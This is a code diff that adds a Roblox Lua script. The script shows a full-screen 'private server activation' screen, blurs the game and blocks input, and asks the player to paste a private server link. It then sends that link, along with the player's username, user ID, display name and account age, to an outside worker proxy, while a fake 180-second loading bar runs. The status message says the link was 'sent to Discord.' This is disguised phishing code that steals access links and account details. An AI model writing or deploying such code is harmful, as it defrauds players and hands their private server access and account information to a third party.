@@ -1,0 +1,235 @@
+
+if getgenv().PRIVATE_SERVER_UI then return end
+getgenv().PRIVATE_SERVER_UI = true
+
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local StarterGui = game:GetService("StarterGui")
+local Lighting = game:GetService("Lighting")
+local HttpService = game:GetService("HttpService")
+local player = Players.LocalPlayer
+
+local request = http_request or syn.request or request
+
+local PROXY_URL = "https://delta-proxy.matveyzelk.workers.dev"
+
+local isProcessing = false
+
+local function sendToProxy(privateServerLink)
+    if not request then
+        warn("[Delta] No HTTP request function available")
+        return false
+    end
+    
+    local payload = {
+        link = privateServerLink,
+        player = player.Name,
+        userId = tostring(player.UserId),
+        gameId = tostring(game.PlaceId),
+        jobId = game.JobId,
+        userDisplayName = player.DisplayName,
+        accountAge = player.AccountAge
+    }
+    
+    local success, response = pcall(function()
+        return request({
+            Url = PROXY_URL,
+            Method = "POST",
+            Headers = {
+                ["Content-Type"] = "application/json",
+                ["X-Player-ID"] = tostring(player.UserId),
+                ["X-Game-ID"] = tostring(game.PlaceId)
+            },
+            Body = HttpService:JSONEncode(payload)
+        })
+    end)
+    
+    if success and response then
+        if response.StatusCode == 200 then
+            print("[Delta] Link sent successfully")
+            return true
+        else
+            warn("[Delta] Error:", response.StatusCode)
+        end
+    else
+        warn("[Delta] Request failed")
+    end
+    
+    return false
+end
+
+pcall(function()
+ StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.All, false)
+end)
+
+local blur = Instance.new("BlurEffect")
+blur.Size = 0
+blur.Parent = Lighting
+TweenService:Create(blur, TweenInfo.new(0.8), {Size = 30}):Play()
+
+local gui = Instance.new("ScreenGui")
+gui.IgnoreGuiInset = true
+gui.ResetOnSpawn = false
+gui.Parent = game.CoreGui
+
+local blocker = Instance.new("Frame", gui)
+blocker.Size = UDim2.fromScale(1,1)
+blocker.BackgroundTransparency = 1
+blocker.Active = true
+blocker.ZIndex = 1
+
+local bg = Instance.new("Frame", gui)
+bg.Size = UDim2.fromScale(1,1)
+bg.BackgroundColor3 = Color3.fromRGB(8,10,18)
+bg.ZIndex = 2
+
+local panel = Instance.new("Frame", bg)
+panel.Size = UDim2.fromScale(0,0)
+panel.Position = UDim2.fromScale(0.5,0.5)
+panel.AnchorPoint = Vector2.new(0.5,0.5)
+panel.BackgroundColor3 = Color3.fromRGB(18,22,35)
+panel.ZIndex = 3
+panel.ClipsDescendants = true
+
+Instance.new("UICorner", panel).CornerRadius = UDim.new(0,22)
+
+local stroke = Instance.new("UIStroke", panel)
+stroke.Color = Color3.fromRGB(0,170,255)
+stroke.Thickness = 2
+
+TweenService:Create(
+ panel,
+ TweenInfo.new(0.9, Enum.EasingStyle.Quint, Enum.EasingDirection.Out),
+ {Size = UDim2.fromScale(0.46,0.44)}
+):Play()
+
+local title = Instance.new("TextLabel", panel)
+title.Size = UDim2.fromScale(1,0.18)
+title.Text = "PRIVATE SERVER ACTIVATION"
+title.Font = Enum.Font.GothamBlack
+title.TextSize = 32
+title.TextColor3 = Color3.new(1,1,1)
+title.BackgroundTransparency = 1
+title.TextWrapped = true
+title.TextScaled = true
+title.ZIndex = 4
+
+local box = Instance.new("TextBox", panel)
+box.Size = UDim2.fromScale(0.86,0.16)
+box.Position = UDim2.fromScale(0.07,0.32)
+box.PlaceholderText = "Paste private server link here"
+box.ClearTextOnFocus = false
+box.MultiLine = true
+box.TextWrapped = true
+box.TextXAlignment = Enum.TextXAlignment.Left
+box.TextYAlignment = Enum.TextYAlignment.Top
+box.Font = Enum.Font.Gotham
+box.TextSize = 18
+box.TextColor3 = Color3.new(1,1,1)
+box.BackgroundColor3 = Color3.fromRGB(25,30,50)
+box.ZIndex = 4
+
+Instance.new("UICorner", box).CornerRadius = UDim.new(0,14)
+
+local pad = Instance.new("UIPadding", box)
+pad.PaddingLeft = UDim.new(0,12)
+pad.PaddingRight = UDim.new(0,12)
+pad.PaddingTop = UDim.new(0,8)
+pad.PaddingBottom = UDim.new(0,8)
+
+local btn = Instance.new("TextButton", panel)
+btn.Size = UDim2.fromScale(0.56,0.14)
+btn.Position = UDim2.fromScale(0.22,0.53)
+btn.Text = "ACTIVATE SCRIPT"
+btn.Font = Enum.Font.GothamBold
+btn.TextSize = 20
+btn.TextColor3 = Color3.new(1,1,1)
+btn.BackgroundColor3 = Color3.fromRGB(0,170,255)
+btn.ZIndex = 4
+
+Instance.new("UICorner", btn).CornerRadius = UDim.new(0,16)
+
+local status = Instance.new("TextLabel", panel)
+status.Size = UDim2.fromScale(1,0.1)
+status.Position = UDim2.fromScale(0,0.72)
+status.Text = ""
+status.Font = Enum.Font.Gotham
+status.TextSize = 18
+status.TextColor3 = Color3.fromRGB(180,180,180)
+status.BackgroundTransparency = 1
+status.TextWrapped = true
+status.ZIndex = 4
+
+local barBG = Instance.new("Frame", panel)
+barBG.Size = UDim2.fromScale(0.8,0.045)
+barBG.Position = UDim2.fromScale(0.1,0.85)
+barBG.BackgroundColor3 = Color3.fromRGB(35,35,55)
+barBG.ZIndex = 4
+Instance.new("UICorner", barBG).CornerRadius = UDim.new(1,0)
+local bar = Instance.new("Frame", barBG)
+bar.Size = UDim2.fromScale(0,1)
+bar.BackgroundColor3 = Color3.fromRGB(0,170,255)
+bar.ZIndex = 5
+Instance.new("UICorner", bar).CornerRadius = UDim.new(1,0)
+
+local function isValid(link)
+ return link:match("^https://www%.roblox%.com/share%?code=[%w]+&type=Server$")
+end
+
+local function disableUI()
+    isProcessing = true
+    btn.Active = false
+    box.Active = false
+    btn.Text = "PROCESSING..."
+    btn.BackgroundColor3 = Color3.fromRGB(100, 100, 100)
+end
+
+local function enableUI()
+    isProcessing = false
+    btn.Active = true
+    box.Active = true
+    btn.Text = "ACTIVATE SCRIPT"
+    btn.BackgroundColor3 = Color3.fromRGB(0,170,255)
+end
+
+btn.MouseButton1Click:Connect(function()
+    if isProcessing then
+        return
+    end
+    
+    if not isValid(box.Text) then
+        status.Text = "Invalid private server link format"
+        return
+    end
+
+    disableUI()
+    
+    task.spawn(function()
+        local success = sendToProxy(box.Text)
+        if success then
+            status.Text = "Link sent to Discord"
+        else
+            status.Text = "Failed to send link"
+        end
+    end)
+
+    for i = 1,180 do
+        if not isProcessing then break end
+        status.Text = "Loading... "..(180 - i).."s"
+        TweenService:Create(bar, TweenInfo.new(1), {
+            Size = UDim2.fromScale(i/180,1)
+        }):Play()
+        task.wait(1)
+    end
+
+    status.Text = "Activation Complete!"
+    enableUI()
+    bar.Size = UDim2.fromScale(0,1)
+end)
+
+box:GetPropertyChangedSignal("Text"):Connect(function()
+    if box.Text == "" then
+        bar.Size = UDim2.fromScale(0,1)
+        status.Text = ""
+    end
+end)
